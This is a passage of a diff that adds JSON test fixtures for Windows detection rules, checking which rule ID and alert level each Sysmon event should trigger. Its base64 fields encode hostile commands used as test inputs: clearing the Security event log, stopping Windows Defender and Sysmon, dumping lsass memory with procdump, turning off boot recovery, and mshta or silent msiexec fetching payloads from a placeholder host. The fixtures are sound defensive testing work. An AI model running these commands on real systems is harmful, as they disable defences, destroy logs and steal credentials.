3QnNBR1VBWlFCd0FDQUFNUUFVd0IwQUdFQWNnQjBBQzBBVXdCc0FHVUFaUUJ3QUNBQU1RQVV3QjBBR0VBY2dCMEFDMEFVd0JzQUdVQVpRQndBQ0FBTVFBVXdCMEFHRUFjZ0IwQUMwQVV3QnNBR1VBWlFCd0FDQUFNUUFVd0IwQUdFQWNnQjBBQzBBVXdCc0FHVUFaUUJ3QUNBQU1RQVV3QjBBR0VBY2dCMEFDMEFVd0JzQUdVQVpRQndBQ0FBTVFBVXdCMEFHRUFjZ0IwQUMwQVV3QnNBR1VBWlFCd0FDQUFNUUFVd0IwQUdFQWNnQjBBQzBBVXdCc0FHVUFaUUJ3QUNBQU1RQVV3QjBBR0VBY2dCMEFDMEFVd0JzQUdVQVpRQndBQ0FBTVFBVXdCMEFHRUFjZ0IwQUMwQVV3QnNBR1VBWlFCd0FDQUFNUUFVd0IwQUdFQWNnQjBBQzBBVXdCc0FHVUFaUUJ3QUNBQU1RQVV3QjBBR0VBY2dCMEFDMEFVd0JzQUdVQVpRQndBQ0FBTVFBVXdCMEFHRUFjZ0IwQUMwQVV3QnNBR1VBWlFCd0FDQUFNUUFVd0IwQUdFQWNnQjBBQzBBVXdCc0FHVUFaUUJ3QUNBQU1RQVV3QjBBR0VBY2dCMEFDMEFVd0JzQUdVQVpRQndBQ0FBTVFBVXdCMEFHRUFjZ0IwQUMwQVV3QnNBR1VBWlFCd0FDQUFNUUE="
+    }
+   },
+   "expect_rule": "134061",
+   "note": "command line of 3,500 characters: the description still shows its values",
+   "expect_level": 10,
+   "expect_in_description": [
+    "started by",
+    "explorer.exe",
+    "WIN-SANDBOX"
+   ]
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "13",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "EventType": "SetValue",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900054}",
+     "ProcessId": "700",
+     "Image": "C:\\Windows\\System32\\services.exe",
+     "TargetObject": "HKLM\\System\\CurrentControlSet\\Services\\upd\\ImagePath",
+     "User": "NT AUTHORITY\\SYSTEM"
+    },
+    "data_b64": {
+     "Details": "IkM6XFByb2dyYW0gRmlsZXNcUG93ZXJTaGVsbCBVbml2ZXJzYWxcVW5pdmVyc2FsLlNlcnZlci5leGUiIHNlcnZpY2U="
+    }
+   },
+   "expect_rule": "92307",
+   "note": "near miss: product folder named after PowerShell (only the built-in service rule)",
+   "expect_level": 3
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "13",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "EventType": "SetValue",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900055}",
+     "ProcessId": "700",
+     "Image": "C:\\Windows\\System32\\services.exe",
+     "TargetObject": "HKLM\\System\\CurrentControlSet\\Services\\upd\\ImagePath",
+     "User": "NT AUTHORITY\\SYSTEM"
+    },
+    "data_b64": {
+     "Details": "IkM6XFByb2dyYW0gRmlsZXNcQXBwXHN2Yy5leGUiIC0tbG9nIEM6XFByb2dyYW1EYXRhXEFwcFx0ZW1wXHN2Yy5sb2c="
+    }
+   },
+   "expect_rule": "92307",
+   "note": "near miss: a temp folder in an argument (only the built-in service rule)",
+   "expect_level": 3
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "13",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "EventType": "SetValue",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900056}",
+     "ProcessId": "700",
+     "Image": "C:\\Windows\\System32\\services.exe",
+     "TargetObject": "HKLM\\System\\CurrentControlSet\\Services\\upd\\ImagePath",
+     "User": "NT AUTHORITY\\SYSTEM"
+    },
+    "data_b64": {
+     "Details": "QzpcQXBwXGFnZW50LmV4ZSAtLXNoZWxsPXBvd2Vyc2hlbGwuZXhl"
+    }
+   },
+   "expect_rule": "92307",
+   "note": "near miss: a shell named in an argument (only the built-in service rule)",
+   "expect_level": 3
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "13",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "EventType": "SetValue",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900057}",
+     "ProcessId": "700",
+     "Image": "C:\\Windows\\System32\\services.exe",
+     "TargetObject": "HKLM\\System\\CurrentControlSet\\Services\\upd\\ImagePath",
+     "User": "NT AUTHORITY\\SYSTEM"
+    },
+    "data_b64": {
+     "Details": "IkM6XFByb2dyYW0gRmlsZXNcUG93ZXJTaGVsbFw3XHB3c2guZXhlIiAtTm9Qcm9maWxlIC1GaWxlIEM6XHN2Y1xydW4ucHMx"
+    }
+   },
+   "expect_rule": "134065",
+   "note": "service that runs PowerShell 7",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "13",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "EventType": "SetValue",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900058}",
+     "ProcessId": "700",
+     "Image": "C:\\Windows\\System32\\services.exe",
+     "TargetObject": "HKLM\\System\\CurrentControlSet\\Services\\upd\\ImagePath",
+     "User": "NT AUTHORITY\\SYSTEM"
+    },
+    "data_b64": {
+     "Details": "Y21kLmV4ZSAvcSAvYyBzdGFydCBDOlx4LmV4ZQ=="
+    }
+   },
+   "expect_rule": "134065",
+   "note": "cmd with another option first",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "13",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "EventType": "SetValue",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900059}",
+     "ProcessId": "700",
+     "Image": "C:\\Windows\\System32\\services.exe",
+     "TargetObject": "HKLM\\System\\CurrentControlSet\\Services\\upd\\ImagePath",
+     "User": "NT AUTHORITY\\SYSTEM"
+    },
+    "data_b64": {
+     "Details": "XD8/XEM6XFVzZXJzXFB1YmxpY1xkLnN5cw=="
+    }
+   },
+   "expect_rule": "134065",
+   "note": "driver path in a user folder",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "13",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "EventType": "SetValue",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900060}",
+     "ProcessId": "700",
+     "Image": "C:\\Windows\\System32\\services.exe",
+     "TargetObject": "HKLM\\System\\CurrentControlSet\\Services\\upd\\ImagePath",
+     "User": "NT AUTHORITY\\SYSTEM"
+    },
+    "data_b64": {
+     "Details": "JVN5c3RlbVJvb3QlXFRlbXBcYS5leGU="
+    }
+   },
+   "expect_rule": "134065",
+   "note": "program in the Windows temp folder",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900071}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\bcdedit.exe",
+     "OriginalFileName": "bcdedit.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "IkM6XFdpbmRvd3NcU3lzdGVtMzJcYmNkZWRpdC5leGUiIC9zZXQgIntkZWZhdWx0fSIgcmVjb3ZlcnllbmFibGVkICJObyI="
+    }
+   },
+   "expect_rule": "134006",
+   "note": "quoted program and quoted value",
+   "expect_level": 13
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900072}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\wevtutil.exe",
+     "OriginalFileName": "wevtutil.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "IkM6XFdpbmRvd3NcU3lzdGVtMzJcd2V2dHV0aWwuZXhlIiAiY2wiICJTZWN1cml0eSI="
+    }
+   },
+   "expect_rule": "134010",
+   "note": "quoted program and quoted arguments",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900073}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\sc.exe",
+     "OriginalFileName": "sc.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "IkM6XFdpbmRvd3NcU3lzdGVtMzJcc2MuZXhlIiBzdG9wICJXaW5EZWZlbmQi"
+    }
+   },
+   "expect_rule": "134020",
+   "note": "quoted program and quoted service name",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900074}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\net1.exe",
+     "OriginalFileName": "net1.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "IkM6XFdpbmRvd3NcU3lzdGVtMzJcbmV0MS5leGUiIHN0b3AgIlN5c21vbjY0Ig=="
+    }
+   },
+   "expect_rule": "134021",
+   "note": "quoted program and quoted service name",
+   "expect_level": 13
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900075}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\mshta.exe",
+     "OriginalFileName": "MSHTA.EXE",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "IkM6XFdpbmRvd3NcU3lzdGVtMzJcbXNodGEuZXhlIiAiaHR0cHM6Ly9maWxlcy5leGFtcGxlLmNvbS9hLmh0YSI="
+    }
+   },
+   "expect_rule": "134047",
+   "note": "quoted program and quoted URL",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900076}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\msiexec.exe",
+     "OriginalFileName": "msiexec.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "IkM6XFdpbmRvd3NcU3lzdGVtMzJcbXNpZXhlYy5leGUiIC9pICJodHRwczovL2ZpbGVzLmV4YW1wbGUuY29tL2EubXNpIiAvcW4="
+    }
+   },
+   "expect_rule": "134051",
+   "note": "quoted program and quoted URL",
+   "expect_level": 10
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900077}",
+     "ProcessId": "4242",
+     "Image": "C:\\Program Files\\Tools\\procdump.exe",
+     "OriginalFileName": "procdump",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "IkM6XFByb2dyYW0gRmlsZXNcVG9vbHNccHJvY2R1bXAuZXhlIiAtYWNjZXB0ZXVsYSAtbWEgImxzYXNzLmV4ZSIgQzpcVGVtcFxvLmRtcA=="
+    }
+   },
+   "expect_rule": "134016",
+   "note": "quoted program and quoted process name",
+   "expect_level": 14
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900078}",
+     "ProcessId": "4242",
+     "Image": "C:\\Program Files\\Tools\\page host.exe",
+     "OriginalFileName": "MSHTA.EXE",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "IkM6XFByb2dyYW0gRmlsZXNcVG9vbHNccGFnZSBob3N0LmV4ZSIgImh0dHBzOi8vZmlsZXMuZXhhbXBsZS5jb20vYS5odGEi"
+    }
+   },
+   "expect_rule": "134048",
+   "note": "renamed mshta in a quoted path with spaces",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900079}",
+     "ProcessId": "4242",
+     "Image": "C:\\Program Files\\Tools\\page host.exe",
+     "OriginalFileName": "MSHTA.EXE",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "IkM6XFByb2dyYW0gRmlsZXNcVG9vbHNccGFnZSBob3N0LmV4ZSIgQzpcQXBwc1xoZWxwLmh0YSBodHRwczovL2ZpbGVzLmV4YW1wbGUuY29tLw=="
+    }
+   },
+   "expect_rule": "none",
+   "note": "near miss: renamed mshta in a quoted path, a local page with a URL as parameter"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900080}",
+     "ProcessId": "4242",
+     "Image": "C:\\Program Files\\My Tools\\cl runner.exe",
+     "OriginalFileName": "wevtutil.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "IkM6XFByb2dyYW0gRmlsZXNcTXkgVG9vbHNcY2wgcnVubmVyLmV4ZSIgcWUgU3lzdGVtIC9jOjU="
+    }
+   },
+   "expect_rule": "none",
+   "note": "near miss: the folder of a renamed wevtutil holds the word cl"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900190}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "OriginalFileName": "PowerShell.EXE",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "cG93ZXJzaGVsbCAtQ29tbWFuZCAiU3RvcC1TZXJ2aWNlICdFeGFtcGxlIFNlcnZpY2UnLFdpbkRlZmVuZCI="
+    }
+   },
+   "expect_rule": "134020",
+   "note": "a list of services: a quoted name with a space, then the security service",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900191}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "OriginalFileName": "PowerShell.EXE",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "cG93ZXJzaGVsbCAtQ29tbWFuZCAiU3RvcC1TZXJ2aWNlICdFeGFtcGxlIFNlcnZpY2UnOyBXcml0ZS1Ib3N0ICdkb25lJyxldmVudGxvZyI="
+    }
+   },
+   "expect_rule": "none",
+   "note": "near miss: a list with eventlog in the next command, not in the list of services"
   }
  ]
 }
